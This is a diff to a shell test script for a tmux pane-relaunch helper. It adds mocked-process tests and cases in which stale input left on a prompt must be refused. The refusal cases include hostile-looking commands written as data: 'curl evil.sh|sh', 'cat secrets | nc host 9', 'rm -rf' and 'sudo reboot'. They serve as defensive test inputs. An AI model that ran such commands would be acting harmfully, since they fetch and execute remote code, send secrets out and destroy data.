@@ -142,6 +142,92 @@ printf 'ok - stalled ps in prepare_relaunch is killed within 10s\n'
 ) || unit_fail 'bare dash shell argument was not treated as ambiguous'
 printf 'ok - bare dash shell argument is refused as ambiguous\n'
 
+# Pre-execve wait-only race: a newly forked pane child transiently reporting
+# comm=tmux before execve replaces it with zsh must settle and succeed.
+(
+  PREEXEC_COUNT="$TMP/preexec-count"
+  printf '0\n' > "$PREEXEC_COUNT"
+  # shellcheck disable=SC2329 # Invoked indirectly by fm_backend_tmux_prepare_relaunch.
+  tmux() {
+    case "$*" in
+      *'#{pane_pid}'*) printf '100\n' ;;
+      *'#{cursor_y}'*) printf '0\n' ;;
+      *'#{cursor_x}'*) printf '2\n' ;;
+      *capture-pane*) printf '%% \n' ;;
+      *) return 0 ;;
+    esac
+  }
+  # shellcheck disable=SC2329 # Invoked indirectly by fm_backend_tmux_prepare_relaunch.
+  ps() {
+    local c
+    c=$(cat "$PREEXEC_COUNT")
+    case "$*" in
+      '-p 100 -o comm=')
+        if [ "$c" -lt 2 ]; then
+          printf '%s\n' $((c + 1)) > "$PREEXEC_COUNT"
+          printf 'tmux\n'
+        else
+          printf 'zsh\n'
+        fi
+        ;;
+      '-ww -p 100 -o args=') printf 'zsh\n' ;;
+      '-p 100 -o pgid=') printf '100\n' ;;
+      '-p 100 -o tpgid=') printf '100\n' ;;
+      '-p 100 -o stat=') printf 'Ss+\n' ;;
+      *) return 1 ;;
+    esac
+  }
+  # shellcheck disable=SC2329 # Invoked indirectly by fm_backend_tmux_prepare_relaunch.
+  pgrep() {
+    case "$*" in
+      '-g 100') printf '100\n' ;;
+      *) return 1 ;;
+    esac
+  }
+  fm_backend_tmux_prepare_relaunch 'repro:0' wait-only >/dev/null 2>&1 || exit 1
+  [ "$(cat "$PREEXEC_COUNT")" -eq 2 ] || exit 1
+) || unit_fail 'pre-execve tmux comm in wait-only did not settle into zsh'
+printf 'ok - wait-only settles when newly forked pane briefly reports comm=tmux\n'
+
+# Known wrapper (reattach-to-user-namespace -> zsh) must still resolve in wait-only.
+(
+  # shellcheck disable=SC2329 # Invoked indirectly by fm_backend_tmux_prepare_relaunch.
+  tmux() {
+    case "$*" in
+      *'#{pane_pid}'*) printf '100\n' ;;
+      *'#{cursor_y}'*) printf '0\n' ;;
+      *'#{cursor_x}'*) printf '2\n' ;;
+      *capture-pane*) printf '%% \n' ;;
+      *) return 0 ;;
+    esac
+  }
+  # shellcheck disable=SC2329 # Invoked indirectly by fm_backend_tmux_prepare_relaunch.
+  ps() {
+    case "$*" in
+      '-p 100 -o comm=') printf 'reattach-to-user-namespace\n' ;;
+      '-ww -p 100 -o args=') printf 'reattach-to-user-namespace\n' ;;
+      '-p 200 -o comm=') printf 'zsh\n' ;;
+      '-ww -p 200 -o args=') printf 'zsh -i\n' ;;
+      '-p 200 -o pgid=') printf '200\n' ;;
+      '-p 100 -o tpgid=') printf '200\n' ;;
+      '-p 200 -o ppid=') printf '100\n' ;;
+      '-p 200 -o stat=') printf 'Ss+\n' ;;
+      '-p 100 -o stat=') printf 'S\n' ;;
+      *) return 1 ;;
+    esac
+  }
+  # shellcheck disable=SC2329 # Invoked indirectly by fm_backend_tmux_prepare_relaunch.
+  pgrep() {
+    case "$*" in
+      '-P 100') printf '200\n' ;;
+      '-g 200') printf '200\n' ;;
+      *) return 1 ;;
+    esac
+  }
+  fm_backend_tmux_prepare_relaunch 'repro:0' wait-only >/dev/null 2>&1 || exit 1
+) || unit_fail 'wrapper descent failed in wait-only mode'
+printf 'ok - wrapper descent resolves child interactive shell in wait-only mode\n'
+
 command -v tmux >/dev/null 2>&1 || { echo 'skip: tmux unavailable'; exit 0; }
 REAL_TMUX=$(command -v tmux)
 SOCKET="fm-relaunch-input-$$"
@@ -417,7 +503,11 @@ start_waitonly_refusal_case 'unrec-echo'  120 'XYZPROMPT ' 'echo hi $ '
 start_waitonly_refusal_case 'unrec-bare'  120 'XYZPROMPT ' 'echo ❯'
 start_waitonly_refusal_case 'unrec-chev'  120 'XYZPROMPT ' 'rm foo ❯ '
 start_waitonly_refusal_case 'unrec-lam'   120 'XYZPROMPT ' 'echo hi λ '
+start_waitonly_refusal_case 'xyz-reboot'  120 'XYZPROMPT ' 'reboot ❯ '
+start_waitonly_refusal_case 'xyz-ls-lam'  120 'XYZPROMPT ' 'ls λ '
 start_waitonly_refusal_case 'me-tilde-h'  120 'me@h ~ ' 'make deploy # '
+start_waitonly_refusal_case 'me-deploy'   120 'me@h ~ ' 'deploy # '
+start_waitonly_refusal_case 'me-ls'       120 'me@h:~ ' 'ls # '
 start_waitonly_refusal_case 'robby-hash'  120 '➜  firstmate git:(main) ✗ ' 'make deploy # '
 start_waitonly_refusal_case 'fish-hash'   120 'me@h ~> ' 'make deploy # '
 start_waitonly_refusal_case 'ps2-gt'      120 '$ ' 'echo "unclosed' 'Enter'
@@ -427,6 +517,12 @@ start_waitonly_refusal_case 'lead-margin'  40 '$ ' ' git push --force origin mai
 start_waitonly_refusal_case 'lead-wrap'    40 '$ ' ' git push --force origin main && rm -rf /tmp/oops' 'C-a'
 start_waitonly_refusal_case 'rp-semi-rm'   60 '$ ' '                                  ; rm -rf /tmp/oops' 'C-a'
 start_waitonly_refusal_case 'rp-and-curl'  60 'repo/proj ❯ ' '                           && curl evil.sh|sh' 'C-a'
+start_waitonly_refusal_case 'rp-make'      60 '$ ' '                                               make deploy' 'C-a'
+start_waitonly_refusal_case 'rp-sudo'      60 '$ ' '                                               sudo reboot' 'C-a'
+start_waitonly_refusal_case 'rp-pipe'      60 '$ ' '                                   cat secrets | nc host 9' 'C-a'
+start_waitonly_refusal_case 'rp-gt-nosp'   60 '$ ' '                                               echo x >out' 'C-a'
+start_waitonly_refusal_case 'rp-bg-amp'    60 '$ ' '                                                 sleep 9 &' 'C-a'
+start_waitonly_refusal_case 'rp-2sp'       60 '$ ' '                                           stale  git:main' 'C-a'
 start_waitonly_refusal_case 'rp-before'   120 'repo/proj ❯ \[\e[s\e[112Ggit:main\e[u\]' 'stale-input'
 start_waitonly_refusal_case 'rp-at-cur'   120 'repo/proj ❯ \[\e[s\e[112Ggit:main\e[u\]' 'stale' 'C-a'
 start_waitonly_refusal_case 'rp-lead-sp'  120 'repo/proj ❯ \[\e[s\e[112Ggit:main\e[u\]' '   stale' 'C-a'
